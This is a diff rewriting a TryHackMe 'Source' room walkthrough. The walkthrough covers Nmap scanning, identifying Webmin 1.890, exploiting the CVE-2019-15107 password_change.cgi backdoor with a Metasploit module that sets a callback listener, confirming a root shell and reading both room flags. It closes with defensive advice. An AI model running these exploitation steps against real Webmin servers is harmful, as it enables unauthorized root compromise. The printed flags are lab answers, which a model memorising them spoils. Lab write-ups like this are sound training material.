@@ -1,382 +1,485 @@
 ---
 layout: default
-title: "TryHackMe Source Writeup: Webmin Backdoor and CVE-2019-15107"
-description: "A Linux exploitation walkthrough for TryHackMe Source, covering Nmap enumeration, Webmin 1.890 fingerprinting, the password_change.cgi backdoor, Metasploit exploitation, and root-level flag retrieval."
+title: "TryHackMe Source Writeup — Webmin Backdoor (CVE-2019-15107)"
+description: "Complete TryHackMe Source walkthrough covering Nmap enumeration, Webmin 1.890 discovery, CVE-2019-15107 exploitation with Metasploit, root access, flags, and defensive recommendations."
 permalink: /writeups/source/
 date: 2026-12-31
-author: Arpit Kumar
-tags:
-  - TryHackMe
-  - Source
-  - Linux
-  - Network Enumeration
-  - Webmin
-  - CVE-2019-15107
-  - Supply Chain Security
-  - Remote Code Execution
-  - Metasploit
-  - Cybersecurity
+categories: [TryHackMe, Linux, Web, Exploitation]
+tags: [TryHackMe, Source, Webmin, CVE-2019-15107, Metasploit, Linux, RCE, CTF]
 ---
 
-# TryHackMe — Source Writeup
+# TryHackMe — Source
 
-**Room:** [Source](https://tryhackme.com/room/source)  
+**Room:** [Source — TryHackMe](https://tryhackme.com/room/source)  
 **Platform:** TryHackMe  
 **Difficulty:** Easy  
 **Operating System:** Linux  
+**Category:** Web Exploitation  
+**Vulnerability:** Webmin Backdoor — CVE-2019-15107  
+**Tools:** Nmap, Web Browser, Metasploit Framework  
 **Author:** Arpit Kumar
 
-**Topics Covered:** Nmap, service fingerprinting, Webmin, CVE-2019-15107, supply-chain compromise, unauthenticated remote code execution, Metasploit, and root-level access.
-
-> **Spoiler Warning:** This walkthrough contains the attack path and both room flags. Try the room independently before following the steps.
-
 ---
 
-## 1. Room Overview
+## 1. Introduction
 
-Source is a Linux boot-to-root room built around a vulnerable Webmin installation. The target exposes Webmin on TCP port `10000`, and service fingerprinting identifies **MiniServ 1.890**. This release is associated with a backdoor in Webmin's password-change functionality.
+The **Source** room on TryHackMe focuses on identifying and exploiting a vulnerable Webmin installation.
 
-The vulnerability is commonly tracked as **CVE-2019-15107**. The vulnerable `password_change.cgi` handler allows command execution through improperly handled input. The backdoored release makes it possible to execute commands without first authenticating to the Webmin interface.
+The target machine runs Webmin version 1.890, which is affected by a backdoor in its password-change functionality. This vulnerability allows an unauthenticated attacker to execute commands remotely on the server.
 
-The important detail is that the compromise involved the software supply chain: malicious code was inserted into the Webmin source/build process and appeared in affected downloads. Rapid7's Metasploit documentation notes that Webmin 1.890 is exploitable with the default installation, while later affected releases had additional configuration requirements.
+The objective is to enumerate the target, identify the vulnerable service, exploit it, obtain root access, and retrieve both flags.
 
-### Attack Path Overview
+### Attack chain
 
 ```text
-Deploy the TryHackMe target
-        |
-        v
-Nmap discovers SSH (22) and Webmin (10000)
-        |
-        v
-Service fingerprint identifies MiniServ 1.890
-        |
-        v
-Research the Webmin password_change.cgi backdoor
-        |
-        v
-Identify CVE-2019-15107 / Webmin backdoor module
-        |
-        v
-Configure exploit/linux/http/webmin_backdoor
-        |
-        v
-Receive a command shell from the target
-        |
-        v
-Verify the shell is already running as root
-        |
-        +----------------------+
-        |                      |
-        v                      v
-Read /home/dark/user.txt   Read /root/root.txt
-        |                      |
-        v                      v
-User flag                 Root flag
+Target Discovery
+      |
+      v
+Nmap Enumeration
+      |
+      v
+Discover SSH and Webmin
+      |
+      v
+Identify Webmin 1.890
+      |
+      v
+Research CVE-2019-15107
+      |
+      v
+Metasploit Exploitation
+      |
+      v
+Obtain Root Shell
+      |
+      v
+Retrieve User and Root Flags
 ```
+
+> **Disclaimer:** This walkthrough documents an authorized TryHackMe training lab. Perform exploitation only against systems you own or have explicit permission to test.
 
 ---
 
-## 2. Lab Setup and Target Information
+## 2. Reconnaissance and Enumeration
 
-Start the TryHackMe AttackBox or connect to the TryHackMe VPN, then deploy the Source lab machine.
+### Step 1 — Identify the target IP
 
-Set the target IP assigned by your own room session:
+Start the TryHackMe machine and connect to the TryHackMe VPN.
 
-```bash
-export TARGET=YOUR_TARGET_IP
-```
-
-If you are connected through the VPN, identify the local interface/address that can reach the target. One useful check is:
+Set the target IP address in your terminal:
 
 ```bash
-ip route get "$TARGET"
+export TARGET=TARGET_IP
 ```
 
-Use the source address shown by that command as the Metasploit `LHOST`. Do not copy an IP address from another walkthrough because TryHackMe assigns target and VPN addresses dynamically.
+Replace `TARGET_IP` with the IP address assigned to your machine.
 
----
-
-## 3. Reconnaissance — Nmap
-
-I would begin with a full TCP port scan to identify the exposed services:
+Check connectivity:
 
 ```bash
-nmap -Pn -p- -T4 --min-rate 1000 -oN all-ports.txt "$TARGET"
+ping -c 4 $TARGET
 ```
 
-After identifying the open ports, run a focused service and default-script scan:
+### Step 2 — Perform a full port scan
+
+Use Nmap to discover all open TCP ports:
 
 ```bash
-nmap -Pn -sC -sV -p22,10000 -oN services.txt "$TARGET"
+nmap -p- --min-rate 3000 -T4 $TARGET -oN full-scan.txt
 ```
 
-### Relevant Services
+**Command explanation:**
 
-The Source target is expected to expose these services:
+- `-p-` — Scans all TCP ports.
+- `--min-rate 3000` — Attempts to send probes at a minimum rate.
+- `-T4` — Uses a faster timing template.
+- `-oN` — Saves results in normal output format.
 
-| Port | Service | Finding |
+The important discovery in this room is:
+
+| Port | Service | Purpose |
 |---|---|---|
-| `22/tcp` | SSH | OpenSSH on the target; no credentials are provided at the start |
-| `10000/tcp` | HTTP over TLS | MiniServ 1.890 (Webmin HTTP server) |
+| 22 | SSH | Secure remote access |
+| 10000 | Webmin / MiniServ | Web-based system administration |
 
-The key finding is the service version on port `10000`. Rather than guessing credentials or spending time on unrelated directories, I would investigate the identified Webmin version and its known security history.
+### Step 3 — Enumerate discovered services
 
----
-
-## 4. Webmin Enumeration
-
-Webmin commonly uses HTTPS on port `10000`. I would inspect the response headers and open the service in a browser:
+Run a targeted scan:
 
 ```bash
-curl -kI "https://$TARGET:10000/"
+nmap -sC -sV -p22,10000 $TARGET -oN service-scan.txt
 ```
 
-Browse to:
+**Options:**
 
-```text
-https://YOUR_TARGET_IP:10000/
-```
+- `-sC` — Runs Nmap's default scripts.
+- `-sV` — Detects service versions.
+- `-p22,10000` — Scans the discovered ports.
 
-The browser may display a certificate warning because the lab service uses a self-signed certificate. That warning is expected in this lab; it does not make the service safe or vulnerable by itself.
+The important finding is the Webmin service running on port **10000**, with the MiniServ version identified as **1.890**.
 
-The Nmap fingerprint `MiniServ 1.890 (Webmin httpd)` is the useful lead. I would record the product and version before searching for a matching vulnerability.
+This version information becomes important during vulnerability research.
 
 ---
 
-## 5. Vulnerability Research — Webmin Backdoor
+## 3. Webmin Enumeration
 
-The room is based on the Webmin password-change backdoor associated with **CVE-2019-15107**. The vulnerable functionality is in `password_change.cgi`; improperly handled input can reach an operating-system command context.
+### Step 4 — Access the Webmin interface
 
-Rapid7 documents the Metasploit module `exploit/linux/http/webmin_backdoor` and explains the affected release history:
-
-- Webmin versions `1.890` through `1.920` were affected by the backdoor in the relevant downloads.
-- The malicious code was inserted into the source/build process on separate occasions.
-- Webmin `1.890` is exploitable in the default installation; later affected releases require the expired-password-change feature to be enabled.
-
-I confirmed the matching exploit in Metasploit rather than selecting an unrelated Webmin module:
+Open the following URL in your browser:
 
 ```text
+https://TARGET_IP:10000
+```
+
+Replace `TARGET_IP` with the target machine's address.
+
+The service uses HTTPS. If the browser displays a self-signed certificate warning, proceed only within the authorized lab environment.
+
+The Webmin login interface should appear.
+
+<INSERT YOUR WEBMIN SCREENSHOT HERE>
+
+### Step 5 — Identify the Webmin version
+
+The Nmap results identify the service as:
+
+```text
+MiniServ 1.890
+```
+
+Webmin is a web-based system administration application used to manage Linux and Unix servers.
+
+An exposed Webmin interface is not necessarily vulnerable by itself. However, the identified version provides a useful lead for further investigation.
+
+---
+
+## 4. Vulnerability Research
+
+### Step 6 — Research Webmin 1.890
+
+Search for known vulnerabilities affecting Webmin 1.890.
+
+The relevant vulnerability is:
+
+**CVE-2019-15107 — Webmin password_change.cgi Backdoor**
+
+The vulnerability affects a backdoored Webmin password-change component. An unauthenticated attacker can exploit the vulnerable functionality to execute operating-system commands remotely.
+
+The affected Webmin releases include versions 1.890 through 1.920, although exploitability depends on the affected build and configuration. Version 1.890 is exploitable in its default installation.
+
+**Why is this vulnerability dangerous?**
+
+- Authentication is not required for the vulnerable request.
+- Attacker-controlled input reaches command execution.
+- Remote commands can execute with the privileges of the Webmin service.
+- The affected default installation can provide root-level access.
+
+**Vulnerability reference:** [Rapid7 — CVE-2019-15107](https://www.rapid7.com/db/vulnerabilities/cve-2019-15107/)
+
+---
+
+## 5. Exploitation Using Metasploit
+
+### Step 7 — Start Metasploit
+
+Launch the Metasploit Framework:
+
+```bash
 msfconsole
-search webmin_backdoor
 ```
 
-The module used for this room is:
+Search for the Webmin vulnerability:
 
 ```text
-exploit/linux/http/webmin_backdoor
+search CVE-2019-15107
 ```
 
----
-
-## 6. Exploitation — Unauthenticated Remote Command Execution
-
-Start Metasploit and load the Webmin backdoor module:
+Alternatively:
 
 ```text
-msfconsole -q
-search webmin_backdoor
-use exploit/linux/http/webmin_backdoor
+search webmin
+```
+
+Locate the module:
+
+```text
+exploit/linux/http/webmin/backdoor
+```
+
+The current Rapid7 module documentation uses this module path. Older Metasploit releases may display the legacy module name `exploit/linux/http/webmin_backdoor`.
+
+Reference: [Rapid7 — Webmin password_change.cgi Backdoor](https://www.rapid7.com/db/modules/exploit/linux/http/webmin_backdoor/)
+
+### Step 8 — Select the exploit
+
+```text
+use exploit/linux/http/webmin/backdoor
+```
+
+Display its configuration options:
+
+```text
 show options
 ```
 
-Configure the target and callback settings. Replace the placeholders with the values from your own lab session:
+Review the required settings before execution.
+
+### Step 9 — Configure the target
+
+Set the target machine's IP address:
 
 ```text
-set RHOSTS YOUR_TARGET_IP
+set RHOSTS TARGET_IP
+```
+
+Set the Webmin service port:
+
+```text
 set RPORT 10000
-set SSL true
-set LHOST YOUR_ATTACKBOX_OR_VPN_IP
-set LPORT 4444
 ```
 
-Check the configuration before running the module:
+Enable SSL:
+
+```text
+set SSL true
+```
+
+Check the available options:
 
 ```text
 show options
-check
 ```
 
-If the module identifies the target as vulnerable, launch the exploit:
+Set any additional required options according to the selected payload and Metasploit's output. If the module requires a callback address, use your TryHackMe VPN interface address.
+
+You can identify your VPN interface using:
+
+```bash
+ip addr
+```
+
+### Step 10 — Execute the exploit
+
+Run the module:
 
 ```text
 run
 ```
 
-The module uses the vulnerable Webmin password-change handler to execute a command payload and connect back to the listener. A successful run should report that a command-shell session has opened.
+Metasploit attempts to exploit the vulnerable Webmin password-change functionality.
 
-> **Important:** Webmin normally runs with root privileges on this target. The resulting shell is therefore expected to have root-level privileges. This room does not require a separate local privilege-escalation step after a successful exploit.
+<INSERT YOUR METASPLOIT EXPLOITATION SCREENSHOT HERE>
+
+If successful, Metasploit provides a command shell or session on the target.
 
 ---
 
-## 7. Shell Access and Privilege Verification
+## 6. Obtaining Root Access
 
-Interact with the session reported by Metasploit. If the session number is `1`, for example:
+### Step 11 — Verify the shell
 
-```text
-sessions
-sessions -i 1
-```
-
-Verify the identity immediately:
+After obtaining the session, execute:
 
 ```bash
 whoami
+```
+
+Then:
+
+```bash
 id
 ```
 
-The expected result is a root identity (`uid=0(root)`). This is the important confirmation: the exploit has provided a privileged shell directly, so continuing to search for SUID binaries or another escalation path is unnecessary for this room.
+The expected result confirms that the session is running as:
 
-For a more usable interactive terminal, try:
-
-```bash
-python3 -c 'import pty; pty.spawn("/bin/bash")'
+```text
+root
 ```
 
-If Python 3 is unavailable, check whether `python` is installed or continue with the shell already provided by Metasploit.
+This demonstrates that the exploitation resulted in root-level command execution.
+
+### Step 12 — Inspect the target system
+
+Check the current working directory:
+
+```bash
+pwd
+```
+
+List the filesystem:
+
+```bash
+ls -la /
+```
+
+Inspect the home directory:
+
+```bash
+ls -la /home
+```
+
+The room's user account is:
+
+```text
+dark
+```
 
 ---
 
-## 8. Retrieving the Flags
+## 7. Capture the Flags
 
-Once root access is confirmed, read the two flag files from their locations on the target.
+### Step 13 — Retrieve the user flag
 
-### User Flag
+Navigate to the user's home directory:
 
 ```bash
-cat /home/dark/user.txt
+cd /home/dark
 ```
+
+List its contents:
+
+```bash
+ls -la
+```
+
+Read the user flag:
+
+```bash
+cat user.txt
+```
+
+**User Flag:**
 
 ```text
 THM{SUPPLY_CHAIN_COMPROMISE}
 ```
 
-### Root Flag
+<INSERT YOUR USER FLAG SCREENSHOT HERE>
+
+### Step 14 — Retrieve the root flag
+
+Navigate to the root user's directory:
 
 ```bash
-cat /root/root.txt
+cd /root
 ```
+
+List its contents:
+
+```bash
+ls -la
+```
+
+Read the root flag:
+
+```bash
+cat root.txt
+```
+
+**Root Flag:**
 
 ```text
 THM{UPDATE_YOUR_INSTALL}
 ```
 
-Enter the flags exactly as shown, including the `THM{...}` wrapper and capitalization.
+<INSERT YOUR ROOT FLAG SCREENSHOT HERE>
 
 ---
 
-## 9. Final Results
+## 8. Understanding the Vulnerability
 
-| Stage | Technique | Result |
-|---|---|---|
-| Reconnaissance | Nmap | Identified SSH and Webmin on port `10000` |
-| Service identification | Version fingerprinting | Found MiniServ `1.890` |
-| Vulnerability research | CVE and exploit research | Matched the Webmin password-change backdoor |
-| Exploitation | Metasploit `webmin_backdoor` | Obtained a command shell |
-| Privilege verification | `whoami` and `id` | Confirmed root-level access |
-| User flag | `/home/dark/user.txt` | `THM{SUPPLY_CHAIN_COMPROMISE}` |
-| Root flag | `/root/root.txt` | `THM{UPDATE_YOUR_INSTALL}` |
+CVE-2019-15107 was associated with a backdoor inserted into Webmin's `password_change.cgi` component.
 
-### Attack Chain Summary
+The vulnerable code allowed attacker-controlled input to reach command-execution functionality without proper validation.
 
-```text
-Nmap scan
-  -> TCP/22 and TCP/10000 discovered
-  -> MiniServ 1.890 identified
-  -> Webmin backdoor researched
-  -> exploit/linux/http/webmin_backdoor selected
-  -> SSL enabled and target/callback configured
-  -> command shell opened
-  -> uid=0(root) verified
-  -> /home/dark/user.txt retrieved
-  -> /root/root.txt retrieved
-```
+The resulting security impact included:
+
+- **Confidentiality:** An attacker could access sensitive information.
+- **Integrity:** An attacker could modify files and system configurations.
+- **Availability:** An attacker could execute commands that disrupt services.
+
+The vulnerability is a useful example of why software supply-chain security matters: compromised software distribution can introduce malicious functionality into an otherwise trusted application.
 
 ---
 
-## 10. Key Takeaways and Defensive Lessons
+## 9. Defensive Lessons and Mitigation
 
-### 10.1 Software Supply-Chain Security
+The Source room demonstrates several important defensive security lessons.
 
-The room demonstrates that a trusted software distribution channel can become a security risk when an upstream source or build process is compromised.
+### 1. Keep software updated
 
-**Defensive recommendations:**
+Upgrade vulnerable Webmin installations to a secure, supported release.
 
-- Obtain administrative software from verified vendor channels.
-- Verify package signatures and checksums before installation.
-- Protect source repositories, build systems, release credentials, and signing keys.
-- Use reproducible builds and maintain provenance for released artifacts where possible.
+### 2. Verify software sources
 
-### 10.2 Patch and Version Management
+Download software only from trusted distribution channels and verify checksums or signatures where available.
 
-The exposed Webmin version is old and affected by a known remote command-execution issue.
+### 3. Restrict administrative interfaces
 
-**Defensive recommendations:**
+Webmin should not be exposed unnecessarily to the public internet.
 
-- Upgrade vulnerable Webmin installations to a vendor-fixed release; version `1.930` addressed this historical issue, but production systems should run a currently supported release.
-- Maintain an inventory of exposed management interfaces and their versions.
-- Monitor vendor advisories and apply security updates promptly.
+Use firewall rules, VPN access, and network segmentation to restrict access.
 
-### 10.3 Management Interface Exposure
+### 4. Apply secure input validation
 
-A system-configuration interface should not be unnecessarily reachable from untrusted networks.
+Applications must validate and safely handle untrusted input before passing data to system commands or interpreters.
 
-**Defensive recommendations:**
+### 5. Monitor suspicious activity
 
-- Restrict TCP port `10000` to trusted management networks or VPN clients.
-- Apply network access controls and multi-factor authentication where supported.
-- Monitor authentication and administrative endpoint activity.
-- Disable unused services and management features.
+Monitor administrative interfaces, authentication logs, unexpected command execution, and unusual outbound connections.
 
-### 10.4 Detection and Monitoring
+### 6. Apply least privilege
 
-Unexpected command execution by a Webmin process can be a strong compromise indicator.
-
-**Defensive recommendations:**
-
-- Review Webmin and system logs for unusual password-change requests.
-- Monitor unexpected child processes spawned by the Webmin service.
-- Alert on unusual outbound connections from management servers.
-- Investigate unexpected Perl command execution and newly created processes or files.
+Administrative services should run with only the privileges they require. Avoid unnecessary root-level execution.
 
 ---
 
-## 11. What I Practiced
+## 10. Key Takeaways
 
-- Full TCP port scanning with Nmap
-- Service and version enumeration
-- HTTPS service inspection
-- Webmin version fingerprinting
-- Vulnerability research using CVE and exploit references
-- Metasploit module selection and configuration
-- Understanding an unauthenticated remote command-execution path
-- Verifying effective privileges after obtaining a shell
-- Locating and retrieving Linux CTF flag files
-- Reviewing supply-chain security and management-interface hardening
+| Topic | Learning |
+|---|---|
+| Reconnaissance | Full TCP port scanning using Nmap |
+| Enumeration | Identifying SSH and Webmin |
+| Service discovery | Detecting Webmin 1.890 |
+| Vulnerability research | Understanding CVE-2019-15107 |
+| Exploitation | Using Metasploit against a vulnerable lab service |
+| Privilege access | Confirming root-level command execution |
+| Flag discovery | Locating user and root flags |
+| Defense | Software updates and supply-chain security |
 
----
+### What I learned
 
-## 12. Conclusion
-
-Source shows how a vulnerable system-management application can turn a software supply-chain compromise into a full host compromise. The key was not a weak SSH password or a complicated local privilege-escalation chain; it was identifying the Webmin version, matching it to the known backdoor, and confirming the privileges of the resulting shell.
-
-The main lesson is to treat software provenance, patch management, and exposure of administrative interfaces as part of the same security boundary. A trusted product is only as trustworthy as the code and build process behind the version that is installed.
-
----
-
-## 13. References and Further Reading
-
-- [TryHackMe — Source](https://tryhackme.com/room/source)
-- [Rapid7 — Webmin password_change.cgi Backdoor Metasploit Module](https://www.rapid7.com/db/modules/exploit/linux/http/webmin_backdoor/)
-- [Rapid7 — Metasploit module documentation](https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/exploit/linux/http/webmin_backdoor.md)
-- [NVD — CVE-2019-15107](https://nvd.nist.gov/vuln/detail/CVE-2019-15107)
-- [Tenable — CVE-2019-15107 Webmin RCE advisory](https://www.tenable.com/blog/cve-2019-15107-exploit-modules-available-for-remote-command-execution-vulnerability-in-webmin)
+- How to identify exposed services using Nmap.
+- How service-version detection helps identify potential vulnerabilities.
+- How to research CVEs and validate a vulnerability in an authorized lab.
+- How to use Metasploit modules.
+- Why vulnerable administrative interfaces are dangerous.
+- How software supply-chain compromises can affect system security.
 
 ---
 
-**Written by Arpit Kumar**  
-Cybersecurity | TryHackMe | CTFs | Linux | Networking | Web Security | Ethical Hacking
+## 11. References
 
-[GitHub](https://github.com/arpitkumar28) | [TryHackMe Writeups Repository](https://github.com/arpitkumar28/TryHackMe)
+1. [TryHackMe — Source Room](https://tryhackme.com/room/source)
+2. [Rapid7 — Webmin Backdoor Metasploit Module](https://www.rapid7.com/db/modules/exploit/linux/http/webmin_backdoor/)
+3. [Rapid7 — CVE-2019-15107](https://www.rapid7.com/db/vulnerabilities/cve-2019-15107/)
+4. [Rapid7 Metasploit Framework](https://github.com/rapid7/metasploit-framework)
 
-*This walkthrough is for educational purposes and documents activity in an authorized TryHackMe lab. Do not use these techniques against systems without explicit permission.*
+---
+
+## 12. Completion Status
+
+**Room:** Source  
+**Status:** Completed  
+**Difficulty:** Easy  
+**Access obtained:** Root  
+**Flags captured:** User + Root
+
+---
+
+*Written by Arpit Kumar*  
+*Cybersecurity | Ethical Hacking | Blue Team | TryHackMe*
+
+[GitHub](https://github.com/arpitkumar28) · [LinkedIn](https://www.linkedin.com/in/arpitkumar0211/) · [TryHackMe Write-ups](https://arpitkumar28.github.io/TryHackMe/)
+
